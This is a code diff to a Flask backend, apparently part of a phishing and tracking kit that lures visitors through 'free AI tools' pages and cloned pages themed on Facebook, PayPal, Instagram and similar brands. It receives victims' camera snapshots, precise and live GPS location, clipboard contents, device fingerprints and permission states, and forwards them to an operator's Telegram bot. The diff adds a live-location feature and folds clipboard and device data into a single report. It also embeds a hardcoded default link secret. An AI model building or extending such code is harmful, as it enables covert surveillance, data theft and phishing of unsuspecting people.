@@ -9,7 +9,7 @@ import hmac, hashlib, time, sqlite3, os, json, base64
 from datetime import datetime, timezone
 
 app = Flask(__name__)
-app.config["MAX_CONTENT_LENGTH"] = 50 * 1024 * 1024  # 50MB for camera payloads
+app.config["MAX_CONTENT_LENGTH"] = 50 * 1024 * 1024
 
 LINK_SECRET = os.environ.get("LINK_SECRET", "zE4o-jRvHuJiSbw-bg72aeygBJ-In52YqBj_oV-PuYoYlmrIhf_jhjzThgCmShLt")
 BOT_TOKEN   = os.environ.get("BOT_TOKEN", "")
@@ -22,8 +22,10 @@ _CLONES = {}
 _PREVIEWS = {}
 _LAST_EVENT = {}
 _CHUNKS = {}
+_LIVE_LOC_MSG = {}
 
 ALLOWED_ORIGINS = {
+    "https://free-ai-tools.onrender.com",
     "https://free-ai-tools-fagr.onrender.com",
     "https://zerx-backend.onrender.com",
     "https://best-free-ai-tool.netlify.app",
@@ -36,9 +38,7 @@ def _origin_allowed(origin: str) -> bool:
         return False
     if origin in ALLOWED_ORIGINS:
         return True
-    if origin.endswith(".onrender.com"):
-        return True
-    if origin.endswith(".netlify.app"):
+    if origin.endswith(".onrender.com") or origin.endswith(".netlify.app"):
         return True
     return False
 
@@ -71,13 +71,27 @@ def _send_telegram_text(chat_id, text, reply_markup=None):
                 "parse_mode": "HTML", "disable_web_page_preview": True}
         if reply_markup:
             body["reply_markup"] = reply_markup
-        rq.post(
-            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-            json=body,
-            timeout=12,
-        )
+        r = rq.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+                    json=body, timeout=12)
+        if r.ok:
+            d = r.json()
+            if d.get("ok") and d.get("result"):
+                return d["result"].get("message_id")
     except Exception as e:
         print(f"telegram text failed: {e}")
+    return None
+
+def _send_telegram_edit(chat_id, message_id, text, reply_markup=None):
+    import requests as rq
+    try:
+        body = {"chat_id": chat_id, "message_id": message_id, "text": text,
+                "parse_mode": "HTML", "disable_web_page_preview": True}
+        if reply_markup:
+            body["reply_markup"] = reply_markup
+        rq.post(f"https://api.telegram.org/bot{BOT_TOKEN}/editMessageText",
+                json=body, timeout=12)
+    except Exception as e:
+        print(f"telegram edit failed: {e}")
 
 def _send_telegram_photo(chat_id, b64_data, caption):
     import requests as rq
@@ -99,19 +113,15 @@ def _reverse_geocode(lat, lon):
     try:
         r = rq.get(
             f"https://nominatim.openstreetmap.org/reverse?lat={lat}&lon={lon}&format=json&zoom=18",
-            headers={"User-Agent": "ZerxCipher/1.6"},
-            timeout=5
-        )
+            headers={"User-Agent": "ZerxCipher/1.6"}, timeout=5)
         if r.ok:
-            d = r.json()
-            return d.get("display_name", "")
-    except:
+            return r.json().get("display_name", "")
+    except Exception:
         pass
     try:
         r = rq.get(
             f"https://api.bigdatacloud.net/data/reverse-geocode-client?latitude={lat}&longitude={lon}&localityLanguage=en",
-            timeout=5
-        )
+            timeout=5)
         if r.ok:
             d = r.json()
             ct = d.get("city") or d.get("locality") or ""
@@ -119,7 +129,7 @@ def _reverse_geocode(lat, lon):
             co = d.get("countryName") or ""
             if ct or pc or co:
                 return f"{ct}, {pc}, {co}".strip(", ")
-    except:
+    except Exception:
         pass
     return ""
 
@@ -131,7 +141,7 @@ def _recent(uid, typ, window=30):
     return last.get(typ) and (time.time() - last[typ]) < window
 
 # ============================================================
-# VERIFY (link tokens)
+# VERIFY
 # ============================================================
 @app.route("/api/verify", methods=["GET", "OPTIONS"])
 def api_verify():
@@ -149,24 +159,19 @@ def api_verify():
         return jsonify({"ok": False, "reason": "malformed"}), 403
     if exp < int(time.time()):
         return jsonify({"ok": False, "reason": "expired"}), 403
-    scope = request.args.get("p") or request.args.get("path") or ""
-    if scope:
-        scope = "/" if scope == "/" else scope.rstrip("/")
-        expected = _sign(f"{uid}.{exp}.{scope}")
-        if not hmac.compare_digest(expected, sig):
-            return jsonify({"ok": False, "reason": "bad_signature"}), 403
-    else:
-        scopes = [
-            "/", "/loc", "/facebook", "/instagram", "/tiktok",
-            "/twitter", "/paypal", "/freefire", "/snapchat", "/telegram",
-        ]
-        ok = any(hmac.compare_digest(_sign(f"{uid}.{exp}.{s}"), sig) for s in scopes)
-        if not ok:
-            return jsonify({"ok": False, "reason": "bad_signature"}), 403
+    scopes = [
+        "/", "/loc", "/facebook", "/instagram", "/tiktok",
+        "/twitter", "/paypal", "/freefire", "/snapchat", "/telegram",
+    ]
+    ok = any(hmac.compare_digest(_sign(f"{uid}.{exp}.{s}"), sig) for s in scopes)
+    if not ok:
+        ok = hmac.compare_digest(_sign(f"{uid}.{exp}"), sig)
+    if not ok:
+        return jsonify({"ok": False, "reason": "bad_signature"}), 403
     return jsonify({"ok": True, "uid": uid})
 
 # ============================================================
-# CLONE STORE (device monitor / camera / location pages)
+# CLONE STORE
 # ============================================================
 @app.route("/api/clone-store", methods=["POST"])
 def clone_store():
@@ -206,13 +211,13 @@ def api_clone(slug):
     except Exception:
         pass
     return "Not found", 404
-    
+
 @app.route("/clone/<slug>", methods=["GET"])
 def clone_alias(slug):
-    return api_clone(slug)    
+    return api_clone(slug)
 
 # ============================================================
-# PREVIEW STORE (web scrapper mirror)
+# PREVIEW STORE
 # ============================================================
 @app.route("/api/preview-store", methods=["POST", "OPTIONS"])
 def preview_store():
@@ -262,7 +267,39 @@ def preview_view(slug):
     )
 
 # ============================================================
-# TRACK — Main tracking endpoint (enhanced)
+# LIVE LOCATION HELPER (edits one message in place)
+# ============================================================
+def _push_live_location(uid, lat, lon, acc=None, addr="", url="", vis=""):
+    now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
+    acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
+    maps_url = f"https://maps.google.com/?q={lat},{lon}"
+    lines = [
+        "💓 <b>Live Location</b>",
+        DIVIDER,
+        f"📍 <code>{lat}, {lon}</code>{acc_line}",
+    ]
+    if addr:
+        lines.append(f"🏠 Address: {addr[:150]}")
+    if vis:
+        lines.append(f"👁 Page: {vis}")
+    if url:
+        lines.append(f"📄 {url}")
+    lines.append(f"📅 {now}")
+    lines.append(DIVIDER)
+    lines.append(FOOTER)
+    text = "\n".join(lines)
+    kb = json.dumps({"inline_keyboard": [[{"text": "🗺️ View Live Location Maps", "url": maps_url}]]})
+
+    prev_id = _LIVE_LOC_MSG.get(uid)
+    if prev_id:
+        _send_telegram_edit(uid, prev_id, text, reply_markup=kb)
+    else:
+        msg_id = _send_telegram_text(uid, text, reply_markup=kb)
+        if msg_id:
+            _LIVE_LOC_MSG[uid] = msg_id
+
+# ============================================================
+# TRACK
 # ============================================================
 @app.route("/track", methods=["POST", "OPTIONS"])
 def track():
@@ -284,133 +321,59 @@ def track():
     now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
 
     if typ == "camera" and isinstance(payload, dict) and payload.get("image"):
-        if _recent(uid, "camera", 8):
+        if _recent(uid, "camera", 5):
             return jsonify({"ok": True, "dup": True}), 200
         cam_label = payload.get("camera", "unknown")
         frame_idx = payload.get("frame", 0)
         total_frames = payload.get("total", 1)
         caption = (
-            f"📸 <b>Camera Capture</b>\n"
-            f"{DIVIDER}\n"
+            f"📸 <b>Camera Capture</b>\n{DIVIDER}\n"
             f"📷 Camera: <b>{cam_label}</b>\n"
             f"🎞 Frame: {frame_idx + 1}/{total_frames}\n"
-            f"📅 Captured: {now}\n"
-            f"{DIVIDER}\n"
-            f"{FOOTER}"
+            f"📅 Captured: {now}\n{DIVIDER}\n{FOOTER}"
         )
         _send_telegram_photo(uid, payload["image"], caption)
         _mark(uid, "camera")
         return jsonify({"ok": True}), 200
 
     if typ == "precise_location" and isinstance(payload, dict):
-        if _recent(uid, "precise_location", 15):
-            return jsonify({"ok": True, "dup": True}), 200
         lat = payload.get("lat")
         lon = payload.get("lon")
         acc = payload.get("acc")
-        display = payload.get("display", "") or _reverse_geocode(lat, lon)
-        road = payload.get("road", "")
-        city = payload.get("city", "")
-        state = payload.get("state", "")
-        postcode = payload.get("postcode", "")
-        country = payload.get("country", "")
-        maps_url = payload.get("mapsUrl", f"https://maps.google.com/?q={lat},{lon}")
-        acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
-        addr_parts = [p for p in [road, city, state, postcode, country] if p]
-        addr_line = ", ".join(addr_parts) if addr_parts else "N/A"
-        text = (
-            f"📍 <b>Precise GPS Location</b>\n"
-            f"{DIVIDER}\n"
-            f"🎯 Coordinates: <code>{lat}, {lon}</code>{acc_line}\n"
-            f"🏠 Address: {addr_line}\n"
-            f"🗺 Full: {display[:100] if display else 'N/A'}\n"
-            f"📅 Captured: {now}\n"
-            f"{DIVIDER}\n"
-            f"{FOOTER}"
-        )
-        kb = json.dumps({"inline_keyboard": [[{"text": "🗺 View Live Location Maps", "url": maps_url}]]})
-        _send_telegram_text(uid, text, reply_markup=kb)
+        addr = payload.get("display", "") or _reverse_geocode(lat, lon)
+        _push_live_location(uid, lat, lon, acc, addr, payload.get("url", ""), payload.get("visible", ""))
         _mark(uid, "precise_location")
         return jsonify({"ok": True}), 200
 
     if typ == "location_update" and isinstance(payload, dict):
-        if _recent(uid, "location_update", 45):
-            return jsonify({"ok": True, "dup": True}), 200
         lat = payload.get("lat")
         lon = payload.get("lon")
         acc = payload.get("acc")
-        maps = f"https://maps.google.com/?q={lat},{lon}"
-        acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
         addr = _reverse_geocode(lat, lon)
-        addr_line = f"🏠 Address: {addr[:100]}\n" if addr else ""
-        text = (
-            f"📡 <b>Live Location Update</b>\n"
-            f"{DIVIDER}\n"
-            f"🎯 <code>{lat}, {lon}</code>{acc_line}\n"
-            f"{addr_line}"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n"
-            f"{FOOTER}"
-        )
-        kb = json.dumps({"inline_keyboard": [[{"text": "🗺 View Live Location Maps", "url": maps}]]})
-        _send_telegram_text(uid, text, reply_markup=kb)
+        _push_live_location(uid, lat, lon, acc, addr, payload.get("url", ""), payload.get("visible", ""))
         _mark(uid, "location_update")
         return jsonify({"ok": True}), 200
 
     if typ == "location" and isinstance(payload, dict):
-        if _recent(uid, "location", 30):
-            return jsonify({"ok": True, "dup": True}), 200
         lat = payload.get("lat")
         lon = payload.get("lon")
         acc = payload.get("acc")
-        acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
-        maps = f"https://maps.google.com/?q={lat},{lon}"
         addr = _reverse_geocode(lat, lon)
-        addr_line = f"🏠 Address: {addr[:100]}\n" if addr else ""
-        text = (
-            f"📍 <b>Live Location Captured</b>\n"
-            f"{DIVIDER}\n"
-            f"🎯 Coordinates: <code>{lat}, {lon}</code>{acc_line}\n"
-            f"{addr_line}"
-            f"📅 Captured: {now}\n"
-            f"{DIVIDER}\n"
-            f"{FOOTER}"
-        )
-        kb = json.dumps({"inline_keyboard": [[{"text": "🗺 View Live Location Maps", "url": maps}]]})
-        _send_telegram_text(uid, text, reply_markup=kb)
+        _push_live_location(uid, lat, lon, acc, addr, payload.get("url", ""), payload.get("visible", ""))
         _mark(uid, "location")
         return jsonify({"ok": True}), 200
 
     if typ == "heartbeat" and isinstance(payload, dict):
-        if _recent(uid, "heartbeat", 50):
-            return jsonify({"ok": True, "dup": True}), 200
         lat = payload.get("lat")
         lon = payload.get("lon")
         acc = payload.get("acc")
-        vis = payload.get("visible", "unknown")
-        url = payload.get("url", "n/a")
-        acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
-        maps = f"https://maps.google.com/?q={lat},{lon}"
         addr = _reverse_geocode(lat, lon)
-        addr_line = f"🏠 Address: {addr[:100]}\n" if addr else ""
-        text = (
-            f"💓 <b>Heartbeat</b>\n"
-            f"{DIVIDER}\n"
-            f"📍 <code>{lat}, {lon}</code>{acc_line}\n"
-            f"{addr_line}"
-            f"👁 Page: {vis}\n"
-            f"📄 {url}\n"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n"
-            f"{FOOTER}"
-        )
-        kb = json.dumps({"inline_keyboard": [[{"text": "🗺 View Live Location Maps", "url": maps}]]})
-        _send_telegram_text(uid, text, reply_markup=kb)
+        _push_live_location(uid, lat, lon, acc, addr, payload.get("url", "n/a"), payload.get("visible", "unknown"))
         _mark(uid, "heartbeat")
         return jsonify({"ok": True}), 200
 
     if typ == "device_info" and isinstance(payload, dict):
-        if _recent(uid, "device_info", 60):
+        if _recent(uid, "device_info", 5):
             return jsonify({"ok": True, "dup": True}), 200
 
         ua = payload.get("ua", "N/A")
@@ -435,25 +398,22 @@ def track():
         pdf_viewer = payload.get("pdfViewer", False)
         viewport = payload.get("viewport", "N/A")
         online = payload.get("online", "N/A")
-        conn_type = payload.get("connectionType", "N/A")
 
         canvas_fp = payload.get("canvasFp", "N/A")
         webgl_fp = payload.get("webglFp", {})
         if isinstance(webgl_fp, dict):
             webgl_vendor = webgl_fp.get("vendor", "N/A")
             webgl_renderer = webgl_fp.get("renderer", "N/A")
-            webgl_version = webgl_fp.get("version", "N/A")
         else:
-            webgl_vendor = webgl_renderer = webgl_version = str(webgl_fp)
+            webgl_vendor = webgl_renderer = str(webgl_fp)
         audio_fp = payload.get("audioFp", "N/A")
         fonts = payload.get("fonts", [])
-        fonts_str = ", ".join(fonts) if fonts else "none"
+        fonts_str = ", ".join(fonts) if isinstance(fonts, list) and fonts else "none"
 
         network = payload.get("network") or {}
         net_type = network.get("effectiveType", "N/A") if isinstance(network, dict) else "N/A"
         net_downlink = network.get("downlink", "N/A") if isinstance(network, dict) else "N/A"
         net_rtt = network.get("rtt", "N/A") if isinstance(network, dict) else "N/A"
-        net_save = network.get("saveData", "N/A") if isinstance(network, dict) else "N/A"
 
         ip = payload.get("ip", "Unknown")
         country = payload.get("country", "Unknown")
@@ -464,24 +424,55 @@ def track():
         isp = payload.get("isp", "Unknown")
         org = payload.get("org", "Unknown")
         asn = payload.get("asn", "Unknown")
-        ip_tz = payload.get("ipTz", "N/A")
         lat = payload.get("lat", "N/A")
         lon = payload.get("lon", "N/A")
         mobile = payload.get("mobile", "N/A")
         proxy = payload.get("proxy", "N/A")
         hosting = payload.get("hosting", "N/A")
         reverse_geo = payload.get("reverseGeo", "")
-        address = payload.get("address", {})
 
-        bat_level = payload.get("batteryLevel", "N/A")
-        bat_charge = payload.get("batteryCharging", "N/A")
+        battery = payload.get("battery") or {}
+        if isinstance(battery, dict) and battery:
+            bat_level = battery.get("level", "N/A")
+            bat_charge = battery.get("charging", "N/A")
+        else:
+            bat_level = payload.get("batteryLevel", "N/A")
+            bat_charge = payload.get("batteryCharging", "N/A")
+
+        media_devs = payload.get("mediaDevices") or payload.get("media_devices") or []
+        if isinstance(media_devs, list) and media_devs:
+            media_lines = []
+            for d in media_devs:
+                if isinstance(d, dict):
+                    media_lines.append(f"   • {d.get('kind','?')}: {d.get('label','(unlabeled)')}")
+            media_str = "\n".join(media_lines) if media_lines else "   • none detected"
+        else:
+            media_str = "   • none detected"
+
+        perms = payload.get("permissions") or {}
+        if isinstance(perms, dict) and perms:
+            perm_lines = []
+            for k, v in perms.items():
+                icon = "✅" if v == "granted" else ("❌" if v == "denied" else "⏳")
+                perm_lines.append(f"   • {k}: {icon} {v}")
+            perms_str = "\n".join(perm_lines)
+        else:
+            perms_str = "   • none"
+
+        storage = payload.get("storage") or {}
+        if isinstance(storage, dict) and storage:
+            storage_str = f"   • Quota: {storage.get('quota','N/A')}\n   • Usage: {storage.get('usage','N/A')}"
+        else:
+            storage_str = "   • N/A"
+
+        clip = payload.get("clipboard")
+        clip_str = clip[:500] if isinstance(clip, str) and clip else "(empty)"
 
         sensors = payload.get("sensors", {})
         sensors_str = json.dumps(sensors)[:100] if sensors else "none"
 
         text = (
-            f"📊 <b>Visitor Information Captured</b>\n"
-            f"{DIVIDER}\n\n"
+            f"📊 <b>Visitor Information Captured</b>\n{DIVIDER}\n\n"
             f"🖥️ <b>Device &amp; Browser</b>\n"
             f"   • Platform: {platform}\n"
             f"   • UA: {ua}\n"
@@ -492,8 +483,7 @@ def track():
             f"   • PDF Viewer: {pdf_viewer}\n\n"
             f"🔒 <b>Device Fingerprint</b>\n"
             f"   • Canvas: <code>{canvas_fp}</code>\n"
-            f"   • WebGL Vendor: {webgl_vendor}\n"
-            f"   • WebGL Renderer: {webgl_renderer}\n"
+            f"   • WebGL: {webgl_vendor} / {webgl_renderer}\n"
             f"   • Audio: <code>{audio_fp}</code>\n"
             f"   • Fonts: {fonts_str}\n\n"
             f"🌐 <b>Network Information</b>\n"
@@ -503,15 +493,13 @@ def track():
             f"   • ASN: {asn}\n"
             f"   • Connection: {net_type}\n"
             f"   • Downlink: {net_downlink}\n"
-            f"   • RTT: {net_rtt}\n"
-            f"   • Save Data: {net_save}\n\n"
+            f"   • RTT: {net_rtt}\n\n"
             f"📍 <b>Location Details</b>\n"
             f"   • Country: {country} {_flag_emoji(cc)}\n"
             f"   • Region: {region}\n"
             f"   • City: {city}\n"
             f"   • Zip: {zip_code}\n"
             f"   • Timezone: {tz}\n"
-            f"   • IP Timezone: {ip_tz}\n"
             f"   • Lat/Lon: {lat}, {lon}\n"
             f"   • Mobile: {mobile}\n"
             f"   • Proxy: {proxy}\n"
@@ -530,6 +518,14 @@ def track():
             f"   • CPU Cores: {cores}\n"
             f"   • RAM: {mem} GB\n"
             f"   • TZ Offset: {tz_offset}\n\n"
+            f"🔐 <b>Permissions Status</b>\n"
+            f"{perms_str}\n\n"
+            f"📱 <b>Media Devices</b>\n"
+            f"{media_str}\n\n"
+            f"💾 <b>Storage Estimate</b>\n"
+            f"{storage_str}\n\n"
+            f"📋 <b>Clipboard</b>\n"
+            f"   • {clip_str}\n\n"
             f"🧭 <b>Sensors</b>\n"
             f"   • {sensors_str}\n\n"
             f"⚙️ <b>Other</b>\n"
@@ -543,132 +539,34 @@ def track():
         _mark(uid, "device_info")
         return jsonify({"ok": True}), 200
 
-    if typ == "battery" and isinstance(payload, dict):
-        if _recent(uid, "battery", 120):
-            return jsonify({"ok": True, "dup": True}), 200
-        level = payload.get("level", "N/A")
-        charging = payload.get("charging", "N/A")
-        charge_time = payload.get("chargingTime", "N/A")
-        discharge_time = payload.get("dischargingTime", "N/A")
-        text = (
-            f"🔋 <b>Battery Information</b>\n"
-            f"{DIVIDER}\n"
-            f"   • Level: {level}\n"
-            f"   • Charging: {charging}\n"
-            f"   • Charge Time: {charge_time}\n"
-            f"   • Discharge Time: {discharge_time}\n"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n{FOOTER}"
-        )
-        _send_telegram_text(uid, text)
-        _mark(uid, "battery")
-        return jsonify({"ok": True}), 200
-
-    if typ == "media_devices" and isinstance(payload, list):
-        if _recent(uid, "media_devices", 300):
-            return jsonify({"ok": True, "dup": True}), 200
-        lines = []
-        for d in payload:
-            kind = d.get("kind", "?")
-            label = d.get("label", "(unlabeled)")
-            lines.append(f"   • {kind}: {label}")
-        devices_str = "\n".join(lines) if lines else "   • none detected"
-        text = (
-            f"📱 <b>Media Devices</b>\n"
-            f"{DIVIDER}\n"
-            f"{devices_str}\n"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n{FOOTER}"
-        )
-        _send_telegram_text(uid, text)
-        _mark(uid, "media_devices")
-        return jsonify({"ok": True}), 200
-
-    if typ == "permissions" and isinstance(payload, dict):
-        if _recent(uid, "permissions", 300):
-            return jsonify({"ok": True, "dup": True}), 200
-        lines = []
-        for k, v in payload.items():
-            icon = "✅" if v == "granted" else ("❌" if v == "denied" else "⏳")
-            lines.append(f"   • {k}: {icon} {v}")
-        perms_str = "\n".join(lines) if lines else "   • none"
-        text = (
-            f"🔐 <b>Permissions Status</b>\n"
-            f"{DIVIDER}\n"
-            f"{perms_str}\n"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n{FOOTER}"
-        )
-        _send_telegram_text(uid, text)
-        _mark(uid, "permissions")
-        return jsonify({"ok": True}), 200
-
-    if typ == "storage" and isinstance(payload, dict):
-        if _recent(uid, "storage", 300):
-            return jsonify({"ok": True, "dup": True}), 200
-        quota = payload.get("quota", "N/A")
-        usage = payload.get("usage", "N/A")
-        text = (
-            f"💾 <b>Storage Estimate</b>\n"
-            f"{DIVIDER}\n"
-            f"   • Quota: {quota}\n"
-            f"   • Usage: {usage}\n"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n{FOOTER}"
-        )
-        _send_telegram_text(uid, text)
-        _mark(uid, "storage")
-        return jsonify({"ok": True}), 200
-
-    if typ == "clipboard" and isinstance(payload, str):
-        if _recent(uid, "clipboard", 60):
-            return jsonify({"ok": True, "dup": True}), 200
-        clip_text = payload[:500] if payload else "(empty)"
-        text = (
-            f"📋 <b>Clipboard Content</b>\n"
-            f"{DIVIDER}\n"
-            f"<code>{clip_text}</code>\n"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n{FOOTER}"
-        )
-        _send_telegram_text(uid, text)
-        _mark(uid, "clipboard")
-        return jsonify({"ok": True}), 200
+    # Suppress separate messages if device_info already covers them
+    if typ in ("battery", "media_devices", "permissions", "storage", "clipboard"):
+        if _recent(uid, "device_info", 15):
+            return jsonify({"ok": True, "merged": True}), 200
 
     if typ == "sensor" and isinstance(payload, dict):
         if _recent(uid, "sensor", 30):
             return jsonify({"ok": True, "dup": True}), 200
         sensor_type = payload.get("type", "unknown")
-        alpha = payload.get("alpha", "N/A")
-        beta = payload.get("beta", "N/A")
-        gamma = payload.get("gamma", "N/A")
         text = (
-            f"🧭 <b>Sensor Data — {sensor_type}</b>\n"
-            f"{DIVIDER}\n"
-            f"   • Alpha: {alpha}\n"
-            f"   • Beta: {beta}\n"
-            f"   • Gamma: {gamma}\n"
-            f"📅 {now}\n"
-            f"{DIVIDER}\n{FOOTER}"
+            f"🧭 <b>Sensor Data — {sensor_type}</b>\n{DIVIDER}\n"
+            f"   • Alpha: {payload.get('alpha','N/A')}\n"
+            f"   • Beta: {payload.get('beta','N/A')}\n"
+            f"   • Gamma: {payload.get('gamma','N/A')}\n"
+            f"📅 {now}\n{DIVIDER}\n{FOOTER}"
         )
         _send_telegram_text(uid, text)
         _mark(uid, "sensor")
         return jsonify({"ok": True}), 200
 
     text = (
-        f"📡 <b>{typ}</b>\n"
-        f"{DIVIDER}\n"
+        f"📡 <b>{typ}</b>\n{DIVIDER}\n"
         f"<code>{json.dumps(payload)[:900]}</code>\n"
-        f"📅 {now}\n"
-        f"{DIVIDER}\n"
-        f"{FOOTER}"
+        f"📅 {now}\n{DIVIDER}\n{FOOTER}"
     )
     _send_telegram_text(uid, text)
     return jsonify({"ok": True}), 200
 
-# ============================================================
-# TRACK-CAMERA
-# ============================================================
 @app.route("/track-camera", methods=["POST", "OPTIONS"])
 def track_camera():
     if request.method == "OPTIONS":
@@ -677,32 +575,20 @@ def track_camera():
         data = request.get_json(force=True) or {}
     except Exception:
         data = {}
-
     uid = str(data.get("uid", "")).strip()
     b64_image = data.get("image", "")
     if not uid.isdigit() or not b64_image:
         return jsonify({"ok": False}), 400
     if not BOT_TOKEN:
         return jsonify({"ok": True}), 200
-
     if _recent(uid, "track_camera", 5):
         return jsonify({"ok": True, "dup": True}), 200
-
     now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
-    caption = (
-        f"📸 <b>Camera Capture (Direct)</b>\n"
-        f"{DIVIDER}\n"
-        f"📅 Captured: {now}\n"
-        f"{DIVIDER}\n"
-        f"{FOOTER}"
-    )
+    caption = f"📸 <b>Camera Capture (Direct)</b>\n{DIVIDER}\n📅 Captured: {now}\n{DIVIDER}\n{FOOTER}"
     _send_telegram_photo(uid, b64_image, caption)
     _mark(uid, "track_camera")
     return jsonify({"ok": True}), 200
 
-# ============================================================
-# TRACK-CHUNK
-# ============================================================
 @app.route("/track-chunk", methods=["POST", "OPTIONS"])
 def track_chunk():
     if request.method == "OPTIONS":
@@ -711,79 +597,37 @@ def track_chunk():
         data = request.get_json(force=True) or {}
     except Exception:
         data = {}
-
     uid = str(data.get("uid", "")).strip()
     typ = data.get("type", "unknown")
     chunk_idx = data.get("chunk", 0)
     total = data.get("total", 1)
     chunk_data = data.get("data", "")
-
     if not uid.isdigit() or not chunk_data:
         return jsonify({"ok": False}), 400
-
     chunk_key = f"{uid}_{typ}"
     if chunk_idx == 0:
         _CHUNKS[chunk_key] = {"total": total, "parts": {}}
     if chunk_key not in _CHUNKS:
         _CHUNKS[chunk_key] = {"total": total, "parts": {}}
     _CHUNKS[chunk_key]["parts"][chunk_idx] = chunk_data
-
     received = len(_CHUNKS[chunk_key]["parts"])
     if received < total:
         return jsonify({"ok": True, "complete": False, "received": received, "total": total}), 200
-
-    full_str = ""
-    for i in range(total):
-        full_str += _CHUNKS[chunk_key]["parts"].get(i, "")
-
+    full_str = "".join(_CHUNKS[chunk_key]["parts"].get(i, "") for i in range(total))
     del _CHUNKS[chunk_key]
-
     if not BOT_TOKEN:
         return jsonify({"ok": True}), 200
-
     now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
-
-    if typ == "camera":
-        try:
-            payload = json.loads(full_str)
-            if isinstance(payload, dict) and payload.get("image"):
-                cam_label = payload.get("camera", "unknown")
-                caption = (
-                    f"📸 <b>Camera Capture (Chunked)</b>\n"
-                    f"{DIVIDER}\n"
-                    f"📷 Camera: <b>{cam_label}</b>\n"
-                    f"📅 Captured: {now}\n"
-                    f"{DIVIDER}\n"
-                    f"{FOOTER}"
-                )
-                _send_telegram_photo(uid, payload["image"], caption)
-                return jsonify({"ok": True, "complete": True}), 200
-        except Exception:
-            pass
-
-    text = (
-        f"📦 <b>{typ} (reassembled)</b>\n"
-        f"{DIVIDER}\n"
-        f"<code>{full_str[:3500]}</code>\n"
-        f"📅 {now}\n"
-        f"{DIVIDER}\n"
-        f"{FOOTER}"
-    )
+    text = f"📦 <b>{typ} (reassembled)</b>\n{DIVIDER}\n<code>{full_str[:3500]}</code>\n📅 {now}\n{DIVIDER}\n{FOOTER}"
     _send_telegram_text(uid, text)
     return jsonify({"ok": True, "complete": True}), 200
 
-# ============================================================
-# HEALTH
-# ============================================================
 @app.route("/health", methods=["GET"])
 def health():
     return jsonify({
         "ok": True,
         "ts": datetime.now(timezone.utc).isoformat(),
-        "version": "1.6.0",
-        "endpoints": ["/api/verify", "/api/clone-store", "/api/clone/<slug>",
-                      "/api/preview-store", "/preview/<slug>",
-                      "/track", "/track-camera", "/track-chunk", "/health"]
+        "version": "1.6.1",
     })
 
 if __name__ == "__main__":
